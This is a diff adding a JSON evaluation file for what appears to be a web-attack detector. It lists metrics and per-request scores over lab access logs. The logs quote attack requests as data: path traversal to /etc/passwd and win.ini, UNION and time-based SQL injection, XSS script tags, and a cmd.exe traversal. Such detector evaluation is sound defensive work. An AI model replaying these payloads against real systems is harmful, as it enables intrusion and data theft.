@@ -1,0 +1,1627 @@
+{
+  "model_threshold": 0.44,
+  "alert_threshold": 0.5,
+  "test": {
+    "webattack_dedup": {
+      "precision": 1.0,
+      "recall": 0.9706,
+      "f1": 0.9851,
+      "fpr": 0.0,
+      "accuracy": 0.9944,
+      "confusion": {
+        "tn": 1296,
+        "fp": 0,
+        "fn": 9,
+        "tp": 297
+      },
+      "pr_auc": 0.9934,
+      "roc_auc": 0.9966,
+      "per_type_recall": {
+        "file_upload": 1.0,
+        "lfi": 1.0,
+        "sqli": 1.0,
+        "ssrf": 0.875,
+        "ssti": 0.8961,
+        "xss": 1.0
+      }
+    },
+    "csic2010": {
+      "precision": 0.973,
+      "recall": 0.8445,
+      "f1": 0.9042,
+      "fpr": 0.0222,
+      "accuracy": 0.9128,
+      "confusion": {
+        "tn": 1363,
+        "fp": 31,
+        "fn": 206,
+        "tp": 1119
+      },
+      "pr_auc": 0.9711,
+      "roc_auc": 0.9637,
+      "per_type_recall": {
+        "attack": 0.8445
+      }
+    }
+  },
+  "lab": {
+    "access.log": {
+      "lines": 44,
+      "parsed": 44,
+      "unparsed": [],
+      "flagged": 1,
+      "flagged_with_rule": 0,
+      "flagged_without_rule": 1,
+      "rule_hit_not_flagged": 2,
+      "rows": [
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.018,
+          "merged": 0.015,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.01,
+          "merged": 0.009,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /login.php"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.008,
+          "merged": 0.007,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /dvwa/images/login_logo.png"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.011,
+          "merged": 0.009,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /dvwa/css/login.css"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.014,
+          "merged": 0.012,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /favicon.ico"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.01,
+          "merged": 0.009,
+          "flagged": false,
+          "rules": [],
+          "request": "POST /login.php"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.01,
+          "merged": 0.009,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /setup.php"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.011,
+          "merged": 0.009,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /dvwa/css/main.css"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.011,
+          "merged": 0.01,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /dvwa/js/dvwaPage.js"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.008,
+          "merged": 0.007,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /dvwa/images/spanner.png"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.007,
+          "merged": 0.006,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /dvwa/images/logo.png"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.011,
+          "merged": 0.01,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /dvwa/js/add_event_listeners.js"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.01,
+          "merged": 0.009,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /setup.php"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.01,
+          "merged": 0.009,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /setup.php"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.01,
+          "merged": 0.009,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /setup.php"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.01,
+          "merged": 0.009,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /setup.php"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.01,
+          "merged": 0.009,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /setup.php"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.015,
+          "merged": 0.013,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /instructions.php"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.01,
+          "merged": 0.009,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /setup.php"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.01,
+          "merged": 0.009,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /setup.php"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.01,
+          "merged": 0.009,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /setup.php"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.01,
+          "merged": 0.009,
+          "flagged": false,
+          "rules": [],
+          "request": "POST /setup.php"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.01,
+          "merged": 0.009,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /setup.php"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.01,
+          "merged": 0.009,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /login.php"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.01,
+          "merged": 0.009,
+          "flagged": false,
+          "rules": [],
+          "request": "POST /login.php"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.014,
+          "merged": 0.012,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /index.php"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.017,
+          "merged": 0.015,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /vulnerabilities/upload/"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.01,
+          "merged": 0.009,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /security.php"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.007,
+          "merged": 0.006,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /dvwa/images/lock.png"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.01,
+          "merged": 0.009,
+          "flagged": false,
+          "rules": [],
+          "request": "POST /security.php"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.01,
+          "merged": 0.009,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /security.php"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.728,
+          "merged": 0.618,
+          "flagged": true,
+          "rules": [],
+          "request": "GET /models"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.439,
+          "merged": 0.374,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /props"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.01,
+          "merged": 0.009,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /security.php"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.011,
+          "merged": 0.009,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /dvwa/css/main.css"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.011,
+          "merged": 0.01,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /dvwa/js/dvwaPage.js"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.007,
+          "merged": 0.006,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /dvwa/images/logo.png"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.007,
+          "merged": 0.006,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /dvwa/images/lock.png"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.011,
+          "merged": 0.01,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /dvwa/js/add_event_listeners.js"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.018,
+          "merged": 0.015,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /vulnerabilities/fi/?page=include.php"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.019,
+          "merged": 0.016,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /vulnerabilities/exec/"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.017,
+          "merged": 0.015,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /vulnerabilities/xss_r/"
+        },
+        {
+          "parsed": true,
+          "rule": 0.86,
+          "content": 0.062,
+          "merged": 0.301,
+          "flagged": false,
+          "rules": [
+            "xss_script_or_handler",
+            "crs_932200",
+            "crs_941110"
+          ],
+          "request": "GET /vulnerabilities/xss_r/?name=<script>alert('XSS_TEST')</script>"
+        },
+        {
+          "parsed": true,
+          "rule": 0.86,
+          "content": 0.062,
+          "merged": 0.301,
+          "flagged": false,
+          "rules": [
+            "xss_script_or_handler",
+            "crs_932200",
+            "crs_941110"
+          ],
+          "request": "GET /vulnerabilities/xss_r/?name=<script>alert('Hello')</script>"
+        }
+      ]
+    },
+    "test.log": {
+      "lines": 110,
+      "parsed": 108,
+      "unparsed": [
+        "192.168.202.110 - - [16/Mar/2012:15:40:08 +0700] \"GET /cgi-bin/index.php?action=view&filename=../../../../../../../../../../../../../etc/passwd HTTP/-\" - 0 \"-\" \"Mozilla/4.0 (compatible; MSIE 8.0; Wind",
+        "10.128.0.205 - - [24/Mar/2018:21:50:03 +0700] \"GET ../../../../../../../../../../../../winnt/win.ini HTTP/-\" - 0 \"-\" \"Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0)\" \"-\""
+      ],
+      "flagged": 46,
+      "flagged_with_rule": 42,
+      "flagged_without_rule": 4,
+      "rule_hit_not_flagged": 3,
+      "rows": [
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.007,
+          "merged": 0.006,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /image/35/brand"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.007,
+          "merged": 0.006,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /image/35/brand"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.007,
+          "merged": 0.006,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /image/35/brand"
+        },
+        {
+          "parsed": true,
+          "rule": 0.88,
+          "content": 0.99,
+          "merged": 0.957,
+          "flagged": true,
+          "rules": [
+            "lfi_sensitive_file",
+            "file_upload_executable",
+            "crs_930100"
+          ],
+          "request": "GET /scripts/admin/file_manager.php?action=read&filename=../../../../../../../../etc/passwd"
+        },
+        {
+          "parsed": true,
+          "rule": 0.85,
+          "content": 0.959,
+          "merged": 0.926,
+          "flagged": true,
+          "rules": [
+            "lfi_sensitive_file",
+            "crs_932235",
+            "crs_932236"
+          ],
+          "request": "GET /demos/demo.browse.php?filename=/etc/passwd"
+        },
+        {
+          "parsed": true,
+          "rule": 0.86,
+          "content": 0.995,
+          "merged": 0.955,
+          "flagged": true,
+          "rules": [
+            "sqli_union_or_boolean",
+            "crs_942190",
+            "crs_942480"
+          ],
+          "request": "GET /examples/jsp/jsp2/jspx/ajax.php?rs=__exp__getFeedContent&rsargs[]=-99 UNION SELECT 1114106,2,907689688,4,5,6,7,8,9,0,1,2,3 --"
+        },
+        {
+          "parsed": true,
+          "rule": 0.86,
+          "content": 0.995,
+          "merged": 0.955,
+          "flagged": true,
+          "rules": [
+            "sqli_union_or_boolean",
+            "crs_942190",
+            "crs_942480"
+          ],
+          "request": "GET /examples/jsp/error/index.php?option=weblinks&Itemid=2&catid=-1 UNION SELECT 0,1,2,720432920543,4,5,6,7,8,9,10,11--"
+        },
+        {
+          "parsed": true,
+          "rule": 0.75,
+          "content": 0.966,
+          "merged": 0.901,
+          "flagged": true,
+          "rules": [
+            "dir_scan",
+            "crs_932200",
+            "crs_932240"
+          ],
+          "request": "GET /phpmyadmin/parse_xml.cgi?action=login&filename=frameset.html|id\\x00|"
+        },
+        {
+          "parsed": true,
+          "rule": 0.86,
+          "content": 0.995,
+          "merged": 0.955,
+          "flagged": true,
+          "rules": [
+            "sqli_union_or_boolean",
+            "crs_932200",
+            "crs_942190"
+          ],
+          "request": "GET /index.php?x=browse&category='UNION SELECT '1','2','pixelpost_category_sql_injection.nasl','1331904458','5'--"
+        },
+        {
+          "parsed": true,
+          "rule": 0.86,
+          "content": 0.995,
+          "merged": 0.954,
+          "flagged": true,
+          "rules": [
+            "sqli_union_or_boolean",
+            "crs_942190",
+            "crs_942480"
+          ],
+          "request": "GET /cgi-bin/index.php?act=sm_window&page=event&day=-1 UNION SELECT 1,1331908735,238390503 --"
+        },
+        {
+          "parsed": true,
+          "rule": 0.86,
+          "content": 0.995,
+          "merged": 0.955,
+          "flagged": true,
+          "rules": [
+            "sqli_union_or_boolean",
+            "crs_942190",
+            "crs_942480"
+          ],
+          "request": "GET /cacti/index.php?option=weblinks&Itemid=2&catid=-1 UNION SELECT 0,1,2,194603799416,4,5,6,7,8,9,10,11--"
+        },
+        {
+          "parsed": true,
+          "rule": 0.88,
+          "content": 0.801,
+          "merged": 0.825,
+          "flagged": true,
+          "rules": [
+            "lfi_sensitive_file",
+            "file_upload_executable",
+            "scanner_ua_dirbuster"
+          ],
+          "request": "GET /cfdocs/exampleapp/email/getfile.cfm?filename=c:\\\\boot.ini"
+        },
+        {
+          "parsed": true,
+          "rule": 0.85,
+          "content": 0.97,
+          "merged": 0.934,
+          "flagged": true,
+          "rules": [
+            "lfi_sensitive_file",
+            "crs_932235",
+            "crs_932370"
+          ],
+          "request": "GET /gepi/gestion/savebackup.php?filename=http://192.168.202.118:8080/tzHfyzKbOmspVm?&cmd=cat/etc/passwd"
+        },
+        {
+          "parsed": true,
+          "rule": 0.86,
+          "content": 0.995,
+          "merged": 0.955,
+          "flagged": true,
+          "rules": [
+            "sqli_union_or_boolean",
+            "dir_scan",
+            "crs_942190"
+          ],
+          "request": "GET /phpmyadmin/index.php?option=weblinks&Itemid=2&catid=-1 UNION SELECT 0,1,2,368612312108,4,5,6,7,8,9,10,11--"
+        },
+        {
+          "parsed": true,
+          "rule": 0.86,
+          "content": 0.995,
+          "merged": 0.955,
+          "flagged": true,
+          "rules": [
+            "sqli_union_or_boolean",
+            "crs_932200",
+            "crs_942190"
+          ],
+          "request": "GET /cgi-bin/index.php?x=browse&category='UNION SELECT '1','2','pixelpost_category_sql_injection.nasl','1331923204','5'--"
+        },
+        {
+          "parsed": true,
+          "rule": 0.86,
+          "content": 0.996,
+          "merged": 0.955,
+          "flagged": true,
+          "rules": [
+            "sqli_union_or_boolean",
+            "crs_932200",
+            "crs_942190"
+          ],
+          "request": "GET /scripts/index.php?page=documents&doc=-99' UNION SELECT null,null,'nessus','dcpportal_sql.nasl',null,null,null,null,null,null,null,null--"
+        },
+        {
+          "parsed": true,
+          "rule": 0.9,
+          "content": 0.907,
+          "merged": 0.905,
+          "flagged": true,
+          "rules": [
+            "ssti_template_expression",
+            "crs_932200",
+            "crs_941380"
+          ],
+          "request": "GET /api/set/1/2?value=90700000"
+        },
+        {
+          "parsed": true,
+          "rule": 0.85,
+          "content": 0.99,
+          "merged": 0.948,
+          "flagged": true,
+          "rules": [
+            "path_traversal_plain",
+            "lfi_sensitive_file",
+            "crs_930100"
+          ],
+          "request": "GET /.../.../.../.../.../.../.../.../.../windows/win.ini"
+        },
+        {
+          "parsed": true,
+          "rule": 0.86,
+          "content": 0.992,
+          "merged": 0.953,
+          "flagged": true,
+          "rules": [
+            "xss_script_or_handler",
+            "crs_932200",
+            "crs_941110"
+          ],
+          "request": "GET /login?user=**<script>JavaScript:alert('cpanel_login_user_xss.nasl');</script>"
+        },
+        {
+          "parsed": true,
+          "rule": 0.85,
+          "content": 0.989,
+          "merged": 0.948,
+          "flagged": true,
+          "rules": [
+            "path_traversal_plain",
+            "lfi_sensitive_file",
+            "crs_930100"
+          ],
+          "request": "GET /././././././../../../../../windows/win.ini"
+        },
+        {
+          "parsed": true,
+          "rule": 0.86,
+          "content": 0.972,
+          "merged": 0.939,
+          "flagged": true,
+          "rules": [
+            "xss_script_or_handler",
+            "crs_941110",
+            "crs_941160"
+          ],
+          "request": "GET /<script>foo</script>"
+        },
+        {
+          "parsed": true,
+          "rule": 0.86,
+          "content": 0.773,
+          "merged": 0.799,
+          "flagged": true,
+          "rules": [
+            "xss_script_or_handler",
+            "crs_941110",
+            "crs_941160"
+          ],
+          "request": "GET /index.html?urlmaskfilter=<script>foo</script>"
+        },
+        {
+          "parsed": true,
+          "rule": 0.85,
+          "content": 0.99,
+          "merged": 0.948,
+          "flagged": true,
+          "rules": [
+            "path_traversal_plain",
+            "lfi_sensitive_file",
+            "crs_930100"
+          ],
+          "request": "GET /../../../../../../../../../../../windows/win.ini"
+        },
+        {
+          "parsed": true,
+          "rule": 0.86,
+          "content": 0.976,
+          "merged": 0.941,
+          "flagged": true,
+          "rules": [
+            "xss_script_or_handler",
+            "crs_932200",
+            "crs_932240"
+          ],
+          "request": "GET /Websense/cgi-bin/WsCgiLogin.exe?Page=login&UserName=nessus\"><script>alert('websense_username_xss.nasl')</script>"
+        },
+        {
+          "parsed": true,
+          "rule": 0.85,
+          "content": 0.968,
+          "merged": 0.932,
+          "flagged": true,
+          "rules": [
+            "lfi_sensitive_file",
+            "crs_932200",
+            "crs_942460"
+          ],
+          "request": "GET .\\\\.\\\\.\\\\.\\\\.\\\\.\\\\.\\\\.\\\\.\\\\.\\\\/winnt/win.ini"
+        },
+        {
+          "parsed": true,
+          "rule": 0.75,
+          "content": 0.99,
+          "merged": 0.918,
+          "flagged": true,
+          "rules": [
+            "path_traversal_plain",
+            "crs_930100",
+            "crs_930110"
+          ],
+          "request": "GET /scripts/..\\xc1\\xc1..\\xc1\\xc1..\\xc1\\xc1..\\xc1\\xc1..\\xc1\\xc1../winnt/system32/cmd.exe?/c+dir+c:\\\\+/OG"
+        },
+        {
+          "parsed": true,
+          "rule": 0.85,
+          "content": 0.968,
+          "merged": 0.932,
+          "flagged": true,
+          "rules": [
+            "lfi_sensitive_file",
+            "crs_932200",
+            "crs_942460"
+          ],
+          "request": "GET .\\\\.\\\\.\\\\.\\\\.\\\\.\\\\.\\\\.\\\\.\\\\.\\\\/winnt/win.ini"
+        },
+        {
+          "parsed": true,
+          "rule": 0.85,
+          "content": 0.979,
+          "merged": 0.94,
+          "flagged": true,
+          "rules": [
+            "path_traversal_plain",
+            "lfi_sensitive_file",
+            "crs_932200"
+          ],
+          "request": "GET /\\x80../\\x80../\\x80../\\x80../\\x80../\\x80../windows/win.ini"
+        },
+        {
+          "parsed": true,
+          "rule": 0.85,
+          "content": 0.979,
+          "merged": 0.94,
+          "flagged": true,
+          "rules": [
+            "path_traversal_plain",
+            "lfi_sensitive_file",
+            "crs_932200"
+          ],
+          "request": "GET /\\x80../\\x80../\\x80../\\x80../\\x80../\\x80../windows/win.ini"
+        },
+        {
+          "parsed": true,
+          "rule": 0.86,
+          "content": 0.981,
+          "merged": 0.944,
+          "flagged": true,
+          "rules": [
+            "xss_script_or_handler",
+            "crs_941110",
+            "crs_941160"
+          ],
+          "request": "GET //surgeweb?username_ex=\"><scri<script>alert(42);</script><input type=\"hidden"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.983,
+          "merged": 0.835,
+          "flagged": true,
+          "rules": [],
+          "request": "GET http://10.47.27.55/authentication/login/"
+        },
+        {
+          "parsed": true,
+          "rule": 0.85,
+          "content": 0.989,
+          "merged": 0.947,
+          "flagged": true,
+          "rules": [
+            "lfi_sensitive_file",
+            "crs_930100",
+            "crs_930110"
+          ],
+          "request": "GET /scripts/fake.cgi?arg=/../../../../../winnt/win.ini"
+        },
+        {
+          "parsed": true,
+          "rule": 0.86,
+          "content": 0.99,
+          "merged": 0.951,
+          "flagged": true,
+          "rules": [
+            "xss_script_or_handler",
+            "crs_932200",
+            "crs_941110"
+          ],
+          "request": "GET /logon?onok=\"><script>alert('axon_logon_xss.nasl')</script>"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.98,
+          "merged": 0.833,
+          "flagged": true,
+          "rules": [],
+          "request": "GET http://rfi.nessus.org/check_proxy.html"
+        },
+        {
+          "parsed": true,
+          "rule": 0.86,
+          "content": 0.96,
+          "merged": 0.93,
+          "flagged": true,
+          "rules": [
+            "xss_script_or_handler",
+            "crs_941110",
+            "crs_941160"
+          ],
+          "request": "GET /servlet/webacc?User.lang=<script>foo</script>"
+        },
+        {
+          "parsed": true,
+          "rule": 0.85,
+          "content": 0.99,
+          "merged": 0.948,
+          "flagged": true,
+          "rules": [
+            "path_traversal_plain",
+            "lfi_sensitive_file",
+            "crs_942460"
+          ],
+          "request": "GET /..../..../..../..../..../..../..../..../..../windows/win.ini"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.862,
+          "merged": 0.733,
+          "flagged": true,
+          "rules": [],
+          "request": "GET http://www.wikipedia.org"
+        },
+        {
+          "parsed": true,
+          "rule": 0.85,
+          "content": 0.968,
+          "merged": 0.932,
+          "flagged": true,
+          "rules": [
+            "lfi_sensitive_file",
+            "crs_932200",
+            "crs_942460"
+          ],
+          "request": "GET .\\\\.\\\\.\\\\.\\\\.\\\\.\\\\.\\\\.\\\\.\\\\.\\\\/windows/win.ini"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.877,
+          "merged": 0.746,
+          "flagged": true,
+          "rules": [],
+          "request": "GET /customer/saveBasicInfo?id=&version=&csrf_token=7e3ad709a3cfdc4dd17dedb3ea0d4c2b67f69f11ada0efbb182426b91f6b798a&firstName=سحر+&lastName=شاهقاسی+&username=s"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.01,
+          "merged": 0.008,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /amp-helper-frame.html?appId=a624a1c1-0c93-466a-a546-e146710f97e6&parentOrigin=https://www-zanbil-ir.cdn.ampproject.org"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.005,
+          "merged": 0.004,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /image/58013/productModel/100x100"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.008,
+          "merged": 0.006,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /image/186/brand"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.01,
+          "merged": 0.008,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /image/8727/specialSale?role=mobile"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.012,
+          "merged": 0.01,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /image/180/brand"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.005,
+          "merged": 0.004,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /image/11671/productType/240x180"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.016,
+          "merged": 0.014,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /static/plugins/jquery-1.7.2/js/jquery/jquery-1.7.2.min.js"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.005,
+          "merged": 0.005,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /static/images/guarantees/warranty.png"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.006,
+          "merged": 0.005,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /product/28935/58001/ماشین-ظرفشویی-رومیزی-بوش-مدل-SKS62E28IR"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.022,
+          "merged": 0.019,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /delivery/list"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.02,
+          "merged": 0.017,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /apple-touch-icon-precomposed.png"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.538,
+          "merged": 0.457,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /customer/saveBasicInfo?id=&version=&csrf_token=7e3ad709a3cfdc4dd17dedb3ea0d4c2b67f69f11ada0efbb182426b91f6b798a&firstName=سید+محمد+هادی&lastName=باقری+رستم"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.009,
+          "merged": 0.007,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /settings/logo"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.005,
+          "merged": 0.004,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /image/71/productType/240x180"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.016,
+          "merged": 0.014,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /image/14245?name=33163.jpg&wh=max"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.008,
+          "merged": 0.007,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /static/css/font/wyekan/font.woff"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.019,
+          "merged": 0.016,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /filter/b900,p47,t445"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.013,
+          "merged": 0.011,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /filter/b1,b226,b50"
+        },
+        {
+          "parsed": true,
+          "rule": 0.9,
+          "content": 0.99,
+          "merged": 0.963,
+          "flagged": true,
+          "rules": [
+            "sqli_union_or_boolean",
+            "sqli_time_or_metadata",
+            "ssti_template_expression"
+          ],
+          "request": "GET /image/{{basketItem.id}}?type=productModel');SELECT SLEEP(5)#&wh=50x50"
+        },
+        {
+          "parsed": true,
+          "rule": 0.9,
+          "content": 0.982,
+          "merged": 0.958,
+          "flagged": true,
+          "rules": [
+            "sqli_union_or_boolean",
+            "ssti_template_expression",
+            "crs_932200"
+          ],
+          "request": "GET /image/{{basketItem.id}}?type=productModel') ORDER BY 4800#&wh=50x50"
+        },
+        {
+          "parsed": true,
+          "rule": 0.9,
+          "content": 0.994,
+          "merged": 0.966,
+          "flagged": true,
+          "rules": [
+            "sqli_union_or_boolean",
+            "ssti_template_expression",
+            "crs_932200"
+          ],
+          "request": "GET /image/{{basketItem.id}}?type=productModel&wh=50x50%';SELECT DBMS_PIPE.RECEIVE_MESSAGE(CHR(67)||CHR(83)||CHR(101)||CHR(81),5) FROM DUAL--"
+        },
+        {
+          "parsed": true,
+          "rule": 0.9,
+          "content": 0.996,
+          "merged": 0.967,
+          "flagged": true,
+          "rules": [
+            "sqli_union_or_boolean",
+            "ssti_template_expression",
+            "crs_941380"
+          ],
+          "request": "GET /image/{{basketItem.id}}?type=productModel&wh=50x50 UNION ALL SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL-- fuWO"
+        },
+        {
+          "parsed": true,
+          "rule": 0.9,
+          "content": 0.994,
+          "merged": 0.965,
+          "flagged": true,
+          "rules": [
+            "sqli_union_or_boolean",
+            "ssti_template_expression",
+            "crs_941380"
+          ],
+          "request": "GET /image/{{basketItem.id}}?type=productModel&wh=50x50 UNION ALL SELECT NULL#"
+        },
+        {
+          "parsed": true,
+          "rule": 0.9,
+          "content": 0.994,
+          "merged": 0.966,
+          "flagged": true,
+          "rules": [
+            "sqli_union_or_boolean",
+            "ssti_template_expression",
+            "crs_932200"
+          ],
+          "request": "GET /image/{{basketItem.id}}?type=productModel&wh=50x50') UNION ALL SELECT NULL,NULL,NULL,NULL#"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.011,
+          "merged": 0.01,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /image/32087?name=4300.jpg&wh=50x50"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.009,
+          "merged": 0.008,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /settings/logo"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.015,
+          "merged": 0.013,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /browse/mixer/همزن"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.009,
+          "merged": 0.008,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /static/js/accordion.js?_=1548233697997"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.005,
+          "merged": 0.004,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /image/13/productTypeType"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.008,
+          "merged": 0.007,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /image/67/brand"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.005,
+          "merged": 0.004,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /image/65144/productModel/200x200"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.006,
+          "merged": 0.005,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /image/57095/productModel/150x150"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
+          "content": 0.017,
+          "merged": 0.015,
+          "flagged": false,
+          "rules": [],
+          "request": "GET /image/1221/mainSlideMobile"
+        },
+        {
+          "parsed": true,
+          "rule": 0.0,
